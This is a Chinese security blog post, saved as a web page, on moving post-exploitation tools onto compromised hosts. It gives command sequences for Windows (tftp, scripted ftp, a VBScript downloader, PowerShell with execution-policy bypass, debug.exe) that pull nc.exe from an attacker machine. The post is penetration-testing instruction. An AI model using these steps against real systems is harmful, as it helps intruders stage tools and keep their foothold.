@@ -1,0 +1,396 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介当我们通过信息收集、漏洞利用进入到后渗透阶段时, 我们会拥有一个shell(WEB Shell、Reverse Shell等); 此时我们需要上传一些后渗透工具如: nmap、masscan、nc、其他poc、exp、密码dump软件等;互联网公司的企业内网机器都会安装杀毒软件, 杀毒软件通过已知恶意软件的hash签名库、动态沙箱等技术对恶意软件进行检查, 找到恶意应用并进行清除; 本文主要介">
+<meta property="og:type" content="article">
+<meta property="og:title" content="File Transfers">
+<meta property="og:url" content="https://owefsad.github.io/File-Transfers.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介当我们通过信息收集、漏洞利用进入到后渗透阶段时, 我们会拥有一个shell(WEB Shell、Reverse Shell等); 此时我们需要上传一些后渗透工具如: nmap、masscan、nc、其他poc、exp、密码dump软件等;互联网公司的企业内网机器都会安装杀毒软件, 杀毒软件通过已知恶意软件的hash签名库、动态沙箱等技术对恶意软件进行检查, 找到恶意应用并进行清除; 本文主要介">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2019-07-01T05:20:51.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:32.915Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="文件下载">
+<meta name="twitter:card" content="summary">
+
+
+<link rel="canonical" href="https://owefsad.github.io/File-Transfers.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/File-Transfers.html","path":"File-Transfers.html","title":"File Transfers"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>File Transfers | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%96%87%E7%AB%A0%E7%9B%AE%E5%BD%95"><span class="nav-number">1.</span> <span class="nav-text">文章目录</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#tft"><span class="nav-number">1.0.1.</span> <span class="nav-text">tft</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#ftp"><span class="nav-number">1.0.2.</span> <span class="nav-text">ftp</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#vbs"><span class="nav-number">1.0.3.</span> <span class="nav-text">vbs</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#powershell"><span class="nav-number">1.0.4.</span> <span class="nav-text">powershell</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#debug-exe"><span class="nav-number">1.0.5.</span> <span class="nav-text">debug.exe</span></a></li></ol></li></ol></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/File-Transfers.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="File Transfers | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          File Transfers
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-07-01 13:20:51" itemprop="dateCreated datePublished" datetime="2019-07-01T13:20:51+08:00">2019-07-01</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/%E5%AE%89%E5%85%A8%E7%A0%94%E7%A9%B6/" itemprop="url" rel="index"><span itemprop="name">安全研究</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介<br>当我们通过信息收集、漏洞利用进入到后渗透阶段时, 我们会拥有一个shell(WEB Shell、Reverse Shell等); 此时我们需要上传一些后渗透工具如: nmap、masscan、nc、其他poc、exp、密码dump软件等;<br>互联网公司的企业内网机器都会安装杀毒软件, 杀毒软件通过已知恶意软件的hash签名库、动态沙箱等技术对恶意软件进行检查, 找到恶意应用并进行清除; 本文主要介绍如何在服务器上下载恶意软件完成后渗透, 暂不讨论绕过杀软相关问题。</p>
+<span id="more"></span>
+<h2 id="文章目录"><a href="#文章目录" class="headerlink" title="文章目录"></a>文章目录</h2><ul>
+<li>windows</li>
+<li>linux</li>
+</ul>
+<blockquote>
+<p>Windows</p>
+</blockquote>
+<p>windows系统预安装的程序中可用来下载文件的只有ftp, 因此可通过ftp从自建ftp服务器上下载文件; 在后渗透阶段, 经常遇到webshell, 此时无法使用交互式shell, 因此需要使用非交互式shell进行文件下载, 下面将分别介绍通过tftp&#x2F;ftp&#x2F;vbscript&#x2F;powershell&#x2F;debug.exe进行非交互式文件下载。</p>
+<h4 id="tft"><a href="#tft" class="headerlink" title="tft"></a>tft</h4><figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># kali开启tftp服务</span></span><br><span class="line">$ <span class="built_in">cd</span> ~;<span class="built_in">mkdir</span> tftp;atftpd --daemon --port=69 ./tftp</span><br><span class="line">$ <span class="built_in">cp</span> /usr/share/winwows-binaries/nc.exe ./tftp</span><br><span class="line"></span><br><span class="line"><span class="comment"># windows用tftp下载nc</span></span><br><span class="line">$ tftp -i 10.211.55.4 get nc.exe</span><br></pre></td></tr></table></figure>
+
+<h4 id="ftp"><a href="#ftp" class="headerlink" title="ftp"></a>ftp</h4><figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># kali用python开启ftp服务</span></span><br><span class="line">$ pip install pyftpdlib</span><br><span class="line">$ python -m pyftpdlib -p 21</span><br><span class="line">$ <span class="built_in">mkdir</span> ftp; <span class="built_in">cp</span> /usr/share/windows-binaries/nc.exe ./ftp</span><br><span class="line"></span><br><span class="line"><span class="comment"># Windows用ftp下载nc</span></span><br><span class="line"><span class="comment"># download.txt</span></span><br><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;open 10.211.55.4 21&quot;</span>&gt;ftp.txt</span><br><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;anonymous&quot;</span>&gt;&gt;ftp.txt</span><br><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;anonymous&quot;</span>&gt;&gt;ftp.txt</span><br><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;bin&quot;</span>&gt;&gt;ftp.txt</span><br><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;GET nc.exe&quot;</span>&gt;&gt;ftp.txt</span><br><span class="line">$ <span class="built_in">echo</span> <span class="string">&quot;bye&quot;</span>&gt;&gt;ftp.txt</span><br><span class="line"></span><br><span class="line">$ ftp -s:ftp.txt</span><br></pre></td></tr></table></figure>
+
+<h4 id="vbs"><a href="#vbs" class="headerlink" title="vbs"></a>vbs</h4><figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># Windows vbs wget下载脚本</span></span><br><span class="line"><span class="built_in">echo</span> steUrl = WScript.Arguments.Item(0) &gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> StrFile = Wscript.Arguments.Item(1) &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Const HTTPREQUEST_PROXYSETTING_DEFAULT = 0 &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Const HTTPREQUEST_PROXYSETTING_PRECONFIG = 0 &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Const HTTPREQUEST_PROXYSETTING_DIRECT = 1 &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Const HTTPREQUEST_PROXYSETTING_PROXY = 2 &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Dim http, varByteArray, strData, strBuffer, lngCounter, fs, ts &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Err.Clear &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Set http = Nothing &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Set http = CreateObject(<span class="string">&quot;WinHttp.WinHttpRequest.5.1&quot;</span>) &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> If http Is Nothing Then Set http = CreateObject(<span class="string">&quot;WinHttp.WinHttpRequest&quot;</span>) &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> If http Is Nothing Then Set http = CreateObject(<span class="string">&quot;MSXML2.ServerXMLHTTP&quot;</span>) &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> If http Is Nothing Then Set http = CreateObject(<span class="string">&quot;Microsoft.XMLHTTP&quot;</span>) &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> http.Open <span class="string">&quot;GET&quot;</span>, strURL, False &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> http.Send &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> varByteArray = http.ResponseBody &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Set http = Nothing &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Set fs = CreateObject(<span class="string">&quot;Scripting.FileSystemObject&quot;</span>) &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Set ts = fs.CreateTextFile(StrFile, True) &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> strData = <span class="string">&quot;&quot;</span> &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> strBuffer = <span class="string">&quot;&quot;</span> &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> For lngCounter = 0 to UBound(varByteArray) &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> ts.Write Chr(255 And Ascb(Midb(varByteArray,lngCounter + 1, 1))) &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> Next &gt;&gt; wget.vbs</span><br><span class="line"><span class="built_in">echo</span> ts.Close &gt;&gt; wget.vbs</span><br><span class="line"></span><br><span class="line"><span class="comment"># 下载</span></span><br><span class="line">$ cscript wget.vbs http://10.211.55.4/nc.exe nc.exe</span><br></pre></td></tr></table></figure>
+
+<h4 id="powershell"><a href="#powershell" class="headerlink" title="powershell"></a>powershell</h4><figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$storageDir</span> = <span class="variable">$pwd</span>&quot;</span> &gt; wget.ps1</span><br><span class="line"><span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$webclient</span> = New-Object System.Net.WebClient&quot;</span> &gt;&gt;wget.ps1</span><br><span class="line"><span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$url</span> = <span class="variable">$args</span>[0]&quot;</span> &gt;&gt;wget.ps1</span><br><span class="line"><span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$file</span> = <span class="variable">$args</span>[1]&quot;</span> &gt;&gt;wget.ps1</span><br><span class="line"><span class="built_in">echo</span> <span class="string">&quot;<span class="variable">$webclient</span>.DownloadFile(<span class="variable">$url</span>,<span class="variable">$file</span>)&quot;</span> &gt;&gt;wget.ps1</span><br><span class="line"></span><br><span class="line">$ powershell.exe --ExecutionPolicy Bypass --NoLogo --NonInteractive --NoProfile --File wget.ps1 http://10.211.55.4/nc.exe nc.exe</span><br></pre></td></tr></table></figure>
+
+<h4 id="debug-exe"><a href="#debug-exe" class="headerlink" title="debug.exe"></a>debug.exe</h4><p>在Win32系统上另一个常见的下载工具是<strong>Debug.exe</strong>, debug.exe可作为汇编、反汇编和16进制转储工具; 用debug.exe进行文件传输的方法与使用脚本语言传输的方法类似, 但是使用debug.exe创建的文件最大为64kb, 因此只能用来传递一些小文件, 例如: nc.exe等;</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># kali 将nc.exe创建为debug.exe所需的文件</span></span><br><span class="line">$ <span class="built_in">cd</span> ~/tmp</span><br><span class="line">$ locate nc.exe | grep binaries</span><br><span class="line">$ <span class="built_in">cp</span> /usr/share/windows-binaries/nc.exe ./</span><br><span class="line">$ <span class="built_in">ls</span> -l nc.exe</span><br><span class="line"><span class="comment"># 用upx对文件进行压缩</span></span><br><span class="line">$ upx -9 nc.exe</span><br><span class="line"><span class="comment"># 将压缩后的nc.exe转换为批处理文件</span></span><br><span class="line">$ <span class="built_in">cp</span> /usr/share/windows-binaries/exe2bat.exe ./</span><br><span class="line">$ win exe2bat.exe nc.exe nc.txt</span><br><span class="line"><span class="comment"># 查看并复制nc.txt文本中的内容, 粘贴到windows shell中运行</span></span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p>linux</p>
+</blockquote>
+<p>linux下预安装的软件有很多可用于下载文件, 如: nc、netcat、wget、curl等, 此外, git、ftp、tftp等工具也都可以用于下载文件.</p>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8B%E8%BD%BD/" rel="tag"># 文件下载</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/Win32-Buffer-Overflow-slmail.html" rel="prev" title="Win32 Buffer Overflow (Slmail)">
+                  <i class="fa fa-angle-left"></i> Win32 Buffer Overflow (Slmail)
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/ClientSideAttack.html" rel="next" title="ClientSideAttack">
+                  ClientSideAttack <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
